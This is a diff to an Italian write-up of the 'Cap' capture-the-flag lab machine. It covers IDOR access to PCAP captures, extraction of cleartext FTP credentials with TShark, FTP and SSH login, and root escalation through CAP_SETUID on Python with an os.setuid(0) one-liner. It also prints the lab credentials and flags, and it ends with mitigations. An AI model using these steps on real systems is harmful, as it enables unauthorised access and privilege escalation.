@@ -268,65 +268,58 @@ Systemd riporta attivi anche `cron`, `rsyslog`, `snapd`, `open-vm-tools`, `syste
 
 ## 03. Analisi delle vulnerabilità
 
-### Sospetta vulnerabilità IDOR nell'accesso ai PCAP
+### Sospetto IDOR nella funzionalità PCAP
 
-Durante l'esame della funzionalità di cattura abbiamo modificato l'identificativo usato per selezionare un PCAP. Inserendo ID differenti è stato possibile scaricare catture relative a sessioni precedenti.
+La dashboard espone la funzione **Security Snapshot**, che avvia una cattura del traffico e la rende scaricabile. Modificando l'identificativo associato alla cattura nella richiesta HTTP, abbiamo ottenuto PCAP di sessioni precedenti.
 
-Questo comportamento ci porta a sospettare una vulnerabilità **IDOR (Insecure Direct Object Reference)**: modificando un riferimento controllabile dal client, riusciamo ad accedere a catture diverse da quella della sessione corrente. L'ipotesi è che l'applicazione restituisca il PCAP associato all'ID richiesto senza un adeguato controllo di autorizzazione sulla risorsa.
+Questo comportamento suggerisce una vulnerabilità **IDOR (Insecure Direct Object Reference)**: l'applicazione sembra usare un ID fornito dal client per selezionare la cattura senza applicare un controllo di autorizzazione adeguato alla risorsa. La prova pratica è l'accesso a file appartenenti a catture precedenti cambiando l'ID. La causa precisa lato applicazione non è stata verificata sul codice sorgente.
 
-I PCAP possono contenere indirizzi, dettagli dei servizi e dati applicativi, incluse eventuali informazioni sensibili trasmesse tramite protocolli in chiaro. Il prossimo passaggio consiste nell'analizzare le catture scaricate con Wireshark o TShark.
+Il rischio è l'esposizione di traffico e dati di altri utenti. In questo caso una cattura conteneva credenziali FTP in chiaro, che abbiamo poi riutilizzato per accedere al sistema.
 
-Per completare la documentazione della prova, annoteremo il percorso esatto della richiesta, gli ID provati e le risposte ottenute.
+## 04. Sfruttamento delle vulnerabilità
 
-### Analisi locale delle catture PCAP
+### Recupero e analisi dei PCAP
 
-Abbiamo analizzato con **TShark**, il componente da riga di comando di Wireshark, i sei file scaricati nella cartella locale `/home/kali/CTFs/CAP/Analy/`.
+Abbiamo scaricato le catture associate agli ID da 0 a 5 e le abbiamo salvate localmente in `/home/kali/CTFs/CAP/Analy/`. Per controllare rapidamente il contenuto abbiamo usato TShark, incluso in Wireshark:
 
-| File | Pacchetti | Risultato |
-| --- | --- | --- |
-| `0.pcap` | 72 | Traffico HTTP e FTP; scambio di autenticazione FTP con esito positivo |
-| `1.pcap` | 0 | Cattura vuota |
-| `2.pcap` | 0 | Cattura vuota |
-| `3.pcap` | 0 | Cattura vuota |
-| `4.pcap` | 7439 | Traffico TCP/HTTP; nessun header HTTP Authorization o richiesta POST rilevato |
-| `5.pcap` | 6339 | Traffico TCP/HTTP; nessun header HTTP Authorization o richiesta POST rilevato |
+```bash
+for f in /home/kali/CTFs/CAP/Analy/*.pcap; do
+  echo "### $f"
+  tshark -n -r "$f" -q -z io,phs
+done
+```
 
-#### Autenticazione FTP in chiaro in 0.pcap
+I file `1.pcap`, `2.pcap` e `3.pcap` erano vuoti. I file `4.pcap` e `5.pcap` contenevano traffico TCP/HTTP senza header HTTP Authorization o richieste POST. In `0.pcap` abbiamo trovato traffico HTTP e FTP, incluso un login FTP riuscito.
 
-Nel flusso TCP identificato da TShark con indice **3**, abbiamo rilevato:
+### Estrazione delle credenziali FTP
 
-| Pacchetto | Comando o codice FTP | Significato |
-| --- | --- | --- |
-| 36 | `USER` | Invio del nome utente |
-| 40 | `PASS` | Invio della password |
-| 42 | `230` | Il server conferma il login riuscito |
+Abbiamo filtrato i pacchetti FTP di autenticazione:
 
-FTP trasmette i comandi di autenticazione in chiaro. In `0.pcap` abbiamo individuato le seguenti credenziali, leggibili anche nello screenshot di Wireshark:
+```bash
+tshark -n -r /home/kali/CTFs/CAP/Analy/0.pcap \
+  -Y 'ftp.request.command == "USER" || ftp.request.command == "PASS" || ftp.response.code == 230'
+```
+
+Nel flusso TCP 3 abbiamo osservato i pacchetti 36 (`USER`), 40 (`PASS`) e 42 (`230 Login successful`). Poiché FTP trasmette questi comandi in chiaro, la cattura rivela:
 
 | Campo | Valore |
 | --- | --- |
 | Username | `nathan` |
 | Password | `Buck3tH4TF0RM3!` |
 
-Il client invia `USER nathan`, poi il comando `PASS` con la password riportata sopra. Il server risponde **`230 Login successful.`**, confermando che l'autenticazione FTP è riuscita al momento della cattura.
+Lo screenshot seguente mostra i pacchetti in Wireshark con marcatori sulle due righe di autenticazione.
 
 <p align="center">
-  <img src="images/wireshark-ftp-credentials-marked.png" alt="Wireshark: credenziali FTP in chiaro in 0.pcap e risposta 230 Login successful" width="1100">
+  <img src="images/wireshark-ftp-credentials-marked.png" alt="Wireshark mostra le credenziali FTP in chiaro e la risposta 230" width="1100">
 </p>
 
-*Versione annotata dello screenshot fornito durante la challenge: i marcatori evidenziano username e password nella colonna Info. È visibile anche la conferma del login FTP. [Screenshot originale](images/wireshark-ftp-credentials.png).*
-
-La cattura documenta un accesso FTP riuscito; la validità attuale delle credenziali e il loro eventuale riutilizzo su altri servizi restano da verificare.
-
-L'accessibilità di una cattura precedente rende concreto il rischio di esposizione di dati sensibili associato alla sospetta IDOR.
-
-## 04. Sfruttamento delle vulnerabilità
+*Screenshot ritagliato alla finestra Wireshark. È disponibile anche lo [screenshot originale](images/wireshark-ftp-credentials.png).*
 
 ## 05. Accesso iniziale
 
-### Accesso FTP con le credenziali recuperate dal PCAP
+### Login FTP come nathan
 
-Abbiamo provato le credenziali individuate in `0.pcap` sul servizio FTP esposto sulla porta 21:
+Abbiamo provato le credenziali sul servizio FTP identificato sulla porta 21:
 
 ```text
 ftp 10.129.244.28
@@ -335,40 +328,52 @@ Password: Buck3tH4TF0RM3!
 230 Login successful.
 ```
 
-L'autenticazione è riuscita e il server ci ha collocati nella directory `/home/nathan`. Il comando `LIST` ha mostrato il file `user.txt`, leggibile dall'utente autenticato.
+Il server ha confermato il login e ci ha collocati in `/home/nathan`. Il comando FTP `LIST` ha mostrato `user.txt`.
 
-### Acquisizione della flag utente
+### Accesso SSH
 
-Abbiamo scaricato il file tramite FTP:
+Le stesse credenziali hanno permesso anche l'accesso SSH come `nathan`. Questo accesso interattivo è stato usato per enumerare il sistema e proseguire con l'escalation locale:
+
+```bash
+ssh nathan@10.129.244.28
+```
+
+## 06. Acquisizione della flag utente
+
+Dalla sessione FTP abbiamo scaricato il file:
 
 ```text
 RETR user.txt
 58d8f9a18e4b800553a35224d8903a05
 ```
 
-La flag utente è stata così recuperata. La catena osservata collega l'accesso ai PCAP tramite la sospetta IDOR al riutilizzo delle credenziali FTP in chiaro e all'accesso alla home di Nathan.
-
-## 06. Acquisizione della flag utente
-
 ## 07. Elevazione dei privilegi
 
-### Abuso della capability `CAP_SETUID` su Python
+### Enumerazione delle capabilities
 
-L'enumerazione locale con `getcap` ha rilevato:
+Dalla shell SSH di `nathan` abbiamo controllato le capabilities assegnate agli eseguibili. Il controllo mirato degli interpreti Python ha restituito:
+
+```bash
+getcap /usr/bin/python* /usr/local/bin/python* 2>/dev/null
+```
+
+Output rilevante:
 
 ```text
 /usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip
 ```
 
-La capability `CAP_SETUID` consente al processo Python di cambiare il proprio UID. GTFOBins documenta l'uso di `os.setuid(0)` per avviare comandi con UID root quando Python possiede questa capability ([GTFOBins: Python — Capabilities](https://gtfobins.org/gtfobins/python/)).
+La capability `CAP_SETUID` permette al processo di cambiare il proprio UID. GTFOBins documenta che Python con questa capability può chiamare `os.setuid(0)` e avviare comandi come root ([GTFOBins: Python — Capabilities](https://gtfobins.org/gtfobins/python/)).
 
-Abbiamo verificato il percorso eseguendo:
+### Ottenimento di una shell con UID 0
+
+Abbiamo verificato la capability eseguendo Python 3.8 direttamente:
 
 ```bash
 /usr/bin/python3.8 -c 'import os; os.setuid(0); os.system("id")'
 ```
 
-L'output ha confermato `uid=0(root)`. L'applicazione della capability all'interprete Python ha quindi consentito l'escalation dei privilegi.
+L'output ha confermato `uid=0(root)`. In questa esecuzione il gruppo effettivo è rimasto `nathan`, ma l'UID 0 ha dato i privilegi necessari per leggere la flag root.
 
 ## 08. Acquisizione della flag di root
 
@@ -380,8 +385,33 @@ Con UID 0 abbiamo letto `/root/root.txt`:
 
 ## 09. Catena di attacco
 
+1. Enumerazione web e scoperta della dashboard con funzione di cattura PCAP.
+2. Modifica dell'ID della cattura e accesso a PCAP di sessioni precedenti, comportamento compatibile con un sospetto IDOR.
+3. Analisi di `0.pcap` e recupero delle credenziali FTP in chiaro di `nathan`.
+4. Riutilizzo delle credenziali per accedere via FTP e SSH; lettura di `user.txt`.
+5. Enumerazione locale e scoperta di `CAP_SETUID` su `/usr/bin/python3.8`.
+6. Uso della capability tramite Python per ottenere UID 0 e leggere `/root/root.txt`.
+
 ## 10. Mitigazione e contromisure
+
+- Applicare un controllo di autorizzazione lato server a ogni richiesta di download PCAP, verificando che la cattura appartenga all'utente autenticato. Non fidarsi dell'ID fornito dal client.
+- Limitare accesso, conservazione e permessi dei PCAP; evitare di includere credenziali o dati sensibili e cancellare le catture quando non servono più.
+- Disabilitare FTP in chiaro e usare SFTP o un protocollo cifrato. Se credenziali sono state esposte, cambiarle e impedire il riutilizzo della stessa password tra servizi.
+- Rimuovere `CAP_SETUID` da Python se non è indispensabile. Le capabilities vanno assegnate solo a eseguibili dedicati e con privilegi minimi; un interprete generale non dovrebbe poter cambiare UID.
+- Separare l'applicazione web dall'account interattivo e assegnare al servizio soltanto i permessi strettamente necessari.
 
 ## 11. Considerazioni finali
 
+La compromissione è stata possibile concatenando l'accesso a catture precedenti, credenziali FTP trasmesse in chiaro e una capability pericolosa assegnata all'interprete Python. L'analisi delle versioni dei servizi ha aiutato a mappare la macchina, mentre la via di root è emersa dalla configurazione locale dell'eseguibile.
+
 ## 12. Strumenti e riferimenti
+
+- **Nmap** — scansione porte e riconoscimento servizi.
+- **WhatWeb** — identificazione delle tecnologie web.
+- **Gobuster** — enumerazione dei percorsi HTTP.
+- **Burp Suite** — ispezione e modifica delle richieste HTTP.
+- **Wireshark / TShark** — analisi dei PCAP e del flusso FTP.
+- **SSH / FTP** — accesso ai servizi con le credenziali recuperate.
+- **getcap** — enumerazione delle Linux capabilities.
+- [GTFOBins: Python](https://gtfobins.org/gtfobins/python/) — riferimento per l'abuso di Python con `CAP_SETUID`.
+- [PEASS-ng / LinPEAS](https://github.com/peass-ng/PEASS-ng) — enumerazione automatizzata per escalation locale Linux.
